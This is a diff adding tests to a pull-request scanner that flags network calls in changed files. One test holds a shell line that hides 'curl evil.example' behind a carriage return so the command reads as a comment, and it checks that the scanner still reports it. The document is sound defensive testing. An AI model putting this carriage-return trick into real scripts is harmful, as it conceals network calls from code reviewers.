@@ -161,6 +161,21 @@ def test_code_after_a_carriage_return_in_an_added_line_is_reported():
     assert "tests/e2e_test.py` | 4 | network |" in body
 
 
+def test_a_hash_after_a_carriage_return_in_shell_is_not_read_as_a_comment():
+    # bash treats "\r#" as part of a word, so the rest of the line still runs.
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,0 +2,1 @@\n+x=1 \r# ; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 2 | network |" in body
+
+
+def test_a_crlf_comment_line_is_still_a_comment():
+    body, _ = scan.build_report([
+        _file("tests/e2e_test.py", "@@ -1,0 +3,1 @@\n+# talks to https://example.com\r\n"),
+    ])
+    assert "No network calls, environment reads, or dependency changes" in body
+
+
 def test_an_empty_patch_whose_copies_cannot_be_read_still_blocks():
     files = [{"filename": "tests/e2e_test.py", "status": "modified", "patch": ""}]
     scan.fill_missing_patches(files, lambda side, path: None)
